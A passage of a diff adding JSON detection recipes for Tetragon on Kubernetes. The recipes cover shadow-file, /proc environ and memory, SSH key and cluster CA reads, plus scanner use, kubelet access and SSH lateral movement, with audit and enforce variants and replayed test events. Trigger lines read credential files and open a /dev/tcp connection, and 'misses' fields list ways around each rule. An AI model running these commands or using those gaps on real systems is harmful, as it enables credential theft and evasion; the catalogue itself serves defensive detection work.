+       "verdict": "block",
+       "outcome": "hit",
+       "note": "curl asks for credentials"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/node",
+       "target": "169.254.169.254:80",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "server-side request forgery through the app itself"
+      },
+      {
+       "event": "connect",
+       "process": "/opt/java/openjdk/bin/java",
+       "target": "[::ffff:169.254.169.254]:80",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a Java SDK: its IPv6 socket reports the address in mapped form"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "[fd00:ec2::254]:80",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the IPv6 metadata address on AWS"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "169.254.20.10:53",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "node-local DNS is also link-local, and is not this address"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.4.12:3128",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same request sent through an internal proxy"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "169.254.169.254:80",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "shadow-file-read",
+   "title": "Password hashes read from /etc/shadow",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1003.008"
+   ],
+   "why": "Only login programs need the password hashes. Anything else reading them may be collecting hashes to crack offline.",
+   "misses": [
+    "The node's file reached through a hostPath mount. Its path inside the container is different, for example /host/etc/shadow.",
+    "Programs that map the file into memory. mmap does not pass through this hook."
+   ],
+   "false_positives": [
+    "useradd and other account tools during image builds.",
+    "systemd components and security scanners on nodes.",
+    "cron on nodes, which checks each job's account through PAM before it runs."
+   ],
+   "tune": "Add your scanner's binary to the NotIn list, not its whole directory.",
+   "trigger": "kubectl exec -n prod deploy/web -- cat /etc/shadow > /dev/null",
+   "hook": "security_file_permission",
+   "enforce_note": "Application containers have no reason to read it. The login programs stay excluded.",
+   "variants": {
+    "audit": {
+     "file": "shadow-file-read.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/sbin/sshd, /usr/lib/openssh/sshd-session, /usr/libexec/openssh/sshd-session, /bin/su, /usr/bin/su, /bin/login, /usr/bin/login, /bin/passwd, /usr/bin/passwd, /usr/bin/sudo, /usr/bin/chage, /sbin/unix_chkpwd and /usr/sbin/unix_chkpwd reads a file whose path is /etc/shadow, /etc/shadow-, /etc/gshadow or /etc/gshadow-, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/etc/shadow",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "direct read"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/etc/shadow-",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the backup copy holds hashes too"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/unix_chkpwd",
+       "target": "/etc/shadow",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "PAM checking a password"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/id",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "world-readable and read constantly"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/host/etc/shadow",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the node's file through a hostPath mount"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "shadow-file-read.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running any binary other than /usr/sbin/sshd, /usr/lib/openssh/sshd-session, /usr/libexec/openssh/sshd-session, /bin/su, /usr/bin/su, /bin/login, /usr/bin/login, /bin/passwd, /usr/bin/passwd, /usr/bin/sudo, /usr/bin/chage, /sbin/unix_chkpwd and /usr/sbin/unix_chkpwd reads a file whose path is /etc/shadow, /etc/shadow-, /etc/gshadow or /etc/gshadow-, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/etc/shadow",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "direct read"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/etc/shadow-",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the backup copy holds hashes too"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/unix_chkpwd",
+       "target": "/etc/shadow",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "PAM checking a password"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/id",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "world-readable and read constantly"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/host/etc/shadow",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the node's file through a hostPath mount"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/etc/shadow",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "process-environment-read",
+   "title": "Process environment read through /proc",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1552"
+   ],
+   "why": "Kubernetes secrets passed as environment variables can be read back from /proc/<pid>/environ. /proc/self is a symlink to the real process number, so the recipe matches the end of the path.",
+   "misses": [
+    "The env and printenv commands, which print their own environment without opening a file.",
+    "Programs reading the file in their own code, such as a Python script."
+   ],
+   "false_positives": [
+    "Support-bundle and diagnostics scripts.",
+    "Any file that happens to be named environ."
+   ],
+   "tune": "Mount secrets as files with tight permissions instead of passing them as environment variables.",
+   "trigger": "kubectl exec -n prod deploy/web -- cat /proc/1/environ > /dev/null",
+   "hook": "security_file_permission",
+   "enforce_note": "The listed tools get EPERM. ps is not on the list and keeps working.",
+   "variants": {
+    "audit": {
+     "file": "process-environment-read.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running /bin/cat, /usr/bin/cat, /bin/head, /usr/bin/head, /bin/base64, /usr/bin/base64, /bin/cp, /usr/bin/cp, /bin/grep, /usr/bin/grep, /bin/tar, /usr/bin/tar, /bin/bash, /usr/bin/bash, /usr/bin/curl, /bin/busybox, /bin/tr, /usr/bin/tr, /bin/strings or /usr/bin/strings reads a file whose path ends with /environ, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/1/environ",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the main process's environment"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/strings",
+       "target": "/proc/4121/environ",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "/proc/self/environ as the kernel resolves it"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ps",
+       "target": "/proc/1/environ",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ps with the e option"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/1/status",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "harmless process details"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/1/environ",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a script reads the same file"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "process-environment-read.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running /bin/cat, /usr/bin/cat, /bin/head, /usr/bin/head, /bin/base64, /usr/bin/base64, /bin/cp, /usr/bin/cp, /bin/grep, /usr/bin/grep, /bin/tar, /usr/bin/tar, /bin/bash, /usr/bin/bash, /usr/bin/curl, /bin/busybox, /bin/tr, /usr/bin/tr, /bin/strings or /usr/bin/strings reads a file whose path ends with /environ, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/1/environ",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the main process's environment"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/strings",
+       "target": "/proc/4121/environ",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "/proc/self/environ as the kernel resolves it"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ps",
+       "target": "/proc/1/environ",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "ps with the e option"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/1/status",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "harmless process details"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/1/environ",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a script reads the same file"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/proc/1/environ",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "ssh-private-key-read",
+   "title": "SSH private key read by something other than SSH",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1552.004"
+   ],
+   "why": "Private keys open the next machine. The last name, ssh-privatekey, is the file name of the key in a mounted kubernetes.io/ssh-auth secret.",
+   "misses": [
+    "Keys stored under any other name, such as deploy.pem.",
+    "Keys used through a running ssh-agent instead of read from disk."
+   ],
+   "false_positives": [
+    "Tools with their own SSH library, such as Argo CD, Flux and other Git clients written in Go or Java.",
+    "Backup jobs that read home directories."
+   ],
+   "tune": "Run it for a week, then add your Git tooling to the NotIn list.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'echo test > /tmp/id_rsa; cat /tmp/id_rsa; rm /tmp/id_rsa'",
+   "hook": "security_file_permission",
+   "no_enforce_reason": "Too many Git clients read keys with their own code. Learn the list from audit events first.",
+   "variants": {
+    "audit": {
+     "file": "ssh-private-key-read.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/bin/ssh, /usr/bin/ssh-add, /usr/bin/ssh-agent, /usr/bin/ssh-keygen and /usr/sbin/sshd reads a file whose path ends with /id_rsa, /id_ecdsa, /id_ed25519 or /ssh-privatekey, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/tar",
+       "target": "/root/.ssh/id_ed25519",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "packing up a home directory"
+      },
+      {
+       "event": "file_read",
+       "process": "/bin/cat",
+       "target": "/etc/git-secret/..2026_12_15_09_30_00.123/ssh-privatekey",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a mounted ssh-auth secret"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ssh",
+       "target": "/root/.ssh/id_ed25519",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "normal SSH use"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/root/.ssh/id_ed25519.pub",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the public half"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/keys/deploy.pem",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a key under another name"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "node-pki-read",
+   "title": "Cluster certificate keys read on a node",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1552.004"
+   ],
+   "why": "The cluster CA key can sign new administrators, and admin.conf is one already. Whoever copies them keeps control of the cluster until the CA is replaced.",
+   "misses": [
+    "Reads through a hostPath mount, where the path becomes something like /host/etc/kubernetes/pki.",
+    "Managed control planes (EKS, GKE, AKS): their CA keys are not on machines you can watch."
+   ],
+   "false_positives": [
+    "Administrators using kubectl with admin.conf.",
+    "Certificate expiry monitors and backup jobs.",
+    "Distributions that install the components under other paths."
+   ],
+   "tune": "The paths are kubeadm's. Check where your distribution keeps its keys and binaries.",
+   "trigger": "sudo head -c 1 /etc/kubernetes/admin.conf > /dev/null   # on a control-plane node",
+   "hook": "security_file_permission",
+   "no_enforce_reason": "It runs on control-plane nodes. A missing entry in the allowed list would stop the API server or the kubelet.",
+   "variants": {
+    "audit": {
+     "file": "node-pki-read.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/local/bin/kube-apiserver, /usr/local/bin/kube-controller-manager, /usr/local/bin/kube-scheduler, /usr/local/bin/etcd, /usr/bin/kubelet, /usr/local/bin/kubelet and /usr/bin/kubeadm reads a file whose path starts with /etc/kubernetes/pki/, /etc/kubernetes/admin.conf, /etc/kubernetes/super-admin.conf or /var/lib/kubelet/pki/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those). Prefix compares bytes, not directories: /etc/kubernetes/admin.conf also matches /etc/kubernetes/admin.confx. End it with / to mean a directory.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cp",
+       "target": "/etc/kubernetes/pki/ca.key",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "copying the cluster CA key"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/vim",
+       "target": "/etc/kubernetes/admin.conf",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "opening the administrator kubeconfig"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/local/bin/kube-apiserver",
+       "target": "/etc/kubernetes/pki/ca.crt",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the API server loading its certificates"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/kubelet",
+       "target": "/var/lib/kubelet/pki/kubelet-client-2026-12-15-09-30-00.pem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the kubelet rotating its certificate"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/host/etc/kubernetes/pki/ca.key",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same file through a hostPath mount"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "process-memory-read",
+   "title": "Another process's memory read through /proc",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1003.007"
+   ],
+   "why": "Secrets that never touch the disk are still in memory. Reading /proc/<pid>/mem pulls them out, and attackers have used it to take secrets from CI runners.",
+   "misses": [
+    "The process_vm_readv system call and ptrace, which read memory without this file.",
+    "A debugger from the excluded list in the attacker's hands."
+   ],
+   "false_positives": [
+    "Crash handlers and profilers.",
+    "Any file named mem."
+   ],
+   "tune": "Most useful on the namespaces that run CI jobs.",
+   "trigger": "kubectl exec -n prod deploy/web -- head -c 1 /proc/self/mem   # an I/O error is the expected answer",
+   "hook": "security_file_permission",
+   "enforce_note": "Nothing in an application namespace should read another process's memory.",
+   "variants": {
+    "audit": {
+     "file": "process-memory-read.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/bin/gdb, /usr/bin/strace, /go/bin/dlv and /usr/local/bin/dlv reads a file whose path ends with /mem, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/2210/mem",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a script searching a CI runner's memory for secrets"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/dd",
+       "target": "/proc/1/mem",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "dumping the main process"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/gdb",
+       "target": "/proc/2210/mem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a debugger on the excluded list"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/free",
+       "target": "/proc/meminfo",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "memory totals, not contents"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_process_vm_readv",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same read by system call"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "process-memory-read.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running any binary other than /usr/bin/gdb, /usr/bin/strace, /go/bin/dlv and /usr/local/bin/dlv reads a file whose path ends with /mem, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/2210/mem",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a script searching a CI runner's memory for secrets"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/dd",
+       "target": "/proc/1/mem",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "dumping the main process"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/gdb",
+       "target": "/proc/2210/mem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a debugger on the excluded list"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/free",
+       "target": "/proc/meminfo",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "memory totals, not contents"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_process_vm_readv",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same read by system call"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/2210/mem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "network-scanner-exec",
+   "title": "Network scanner started",
+   "tactic": "Discovery",
+   "techniques": [
+    "T1046"
+   ],
+   "why": "After the first pod, an attacker maps the network. Application images seldom contain port scanners, so one that runs was probably brought in.",
+   "misses": [
+    "Scans made with bash, netcat or a small custom program.",
+    "A scanner downloaded under another name. If it runs from /tmp, the temp directory recipe sees it."
+   ],
+   "false_positives": [
+    "Planned security tests.",
+    "Monitoring tools that use nmap for discovery."
+   ],
+   "tune": "Use it together with the temp directory recipe.",
+   "trigger": "kubectl exec -n prod deploy/web -- nmap --version   # needs an image that contains nmap",
+   "hook": "security_bprm_check",
+   "enforce_note": "The scanner fails to start.",
+   "variants": {
+    "audit": {
+     "file": "network-scanner-exec.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is /usr/bin/nmap, /usr/local/bin/nmap, /usr/bin/masscan, /usr/local/bin/masscan, /usr/sbin/zmap or /usr/local/sbin/zmap, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nmap",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "scanning the pod network"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/masscan",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a fast scan of the service range"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ping",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a simple reachability check"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/n",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a scanner under another name"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "10.0.3.17:22",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a port check made by bash itself"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "network-scanner-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /usr/bin/nmap, /usr/local/bin/nmap, /usr/bin/masscan, /usr/local/bin/masscan, /usr/sbin/zmap or /usr/local/sbin/zmap, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nmap",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "scanning the pod network"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/masscan",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a fast scan of the service range"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ping",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a simple reachability check"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/n",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a scanner under another name"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "10.0.3.17:22",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a port check made by bash itself"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nmap",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "kubelet-api-access",
+   "title": "Connection to the kubelet's API",
+   "tactic": "Discovery",
+   "techniques": [
+    "T1613",
+    "T1609"
+   ],
+   "why": "The kubelet on every node lists its pods and can run commands in them. Port 10255 is the old read-only port and needs no login. Application pods have no reason to call either.",
+   "misses": [
+    "The same information taken from the Kubernetes API server.",
+    "A kubelet configured to use other ports."
+   ],
+   "false_positives": [
+    "metrics-server, Prometheus and other monitoring agents.",
+    "The API server, for kubectl logs and kubectl exec."
+   ],
+   "tune": "Leave out the namespaces of your monitoring stack.",
+   "trigger": "kubectl exec -n prod deploy/web -- curl -sk -m 2 https://127.0.0.1:10250/",
+   "hook": "tcp_connect",
+   "enforce_note": "Kills the process that connects. Not for the namespaces that run monitoring.",
+   "variants": {
+    "audit": {
+     "file": "kubelet-api-access.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process opens a TCP connection on port 10250 or 10255, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.0.11:10250",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "asking a node to run a command in another pod"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/python3.12",
+       "target": "10.0.0.11:10255",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "listing pods through the read-only port"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "10.0.0.11:9100",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a metrics endpoint on the same node"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.96.0.1:443",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same question put to the API server"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "kubelet-api-access.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Sigkill",
+     "readback": "Kill the process (SIGKILL) when any process opens a TCP connection on port 10250 or 10255, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.0.11:10250",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "asking a node to run a command in another pod"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/python3.12",
+       "target": "10.0.0.11:10255",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "listing pods through the read-only port"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "10.0.0.11:9100",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a metrics endpoint on the same node"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.96.0.1:443",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same question put to the API server"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.0.11:10250",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "ssh-lateral-movement",
+   "title": "Pod connects to an SSH server",
+   "tactic": "Lateral Movement",
+   "techniques": [
+    "T1021.004"
+   ],
+   "why": "Services in a cluster usually talk over their own ports, not SSH. A pod reaching for port 22 may be trying a stolen key on the next machine.",
+   "misses": [
+    "SSH servers on another port.",
+    "Movement through the Kubernetes API or a remote management tool."
+   ],
+   "false_positives": [
+    "Git over SSH, SFTP jobs and Ansible.",
+    "Administrators using SSH from a node."
+   ],
+   "tune": "Switch Git to HTTPS, or leave out the namespaces that deploy code.",
+   "trigger": "kubectl exec -n prod deploy/web -- bash -c 'exec 3<>/dev/tcp/127.0.0.1/22'",
+   "hook": "tcp_connect",
+   "enforce_note": "Kills the process that connects. Check for Git and SFTP jobs first.",
+   "variants": {
+    "audit": {
+     "file": "ssh-lateral-movement.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process opens a TCP connection on port 22, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/ssh",
+       "target": "10.0.0.12:22",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "trying a key on a node"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/python3.12",
+       "target": "10.0.0.13:22",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a script guessing passwords"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/git",
+       "target": "203.0.113.9:443",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "Git over HTTPS"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/ssh",
+       "target": "10.0.0.12:2222",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "an SSH server on another port"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "ssh-lateral-movement.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Sigkill",
+     "readback": "Kill the process (SIGKILL) when any process opens a TCP connection on port 22, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/ssh",
+       "target": "10.0.0.12:22",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "trying a key on a node"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/python3.12",
+       "target": "10.0.0.13:22",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a script guessing passwords"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/git",
+       "target": "203.0.113.9:443",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "Git over HTTPS"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/ssh",
+       "target": "10.0.0.12:2222",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "an SSH server on another port"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/ssh",
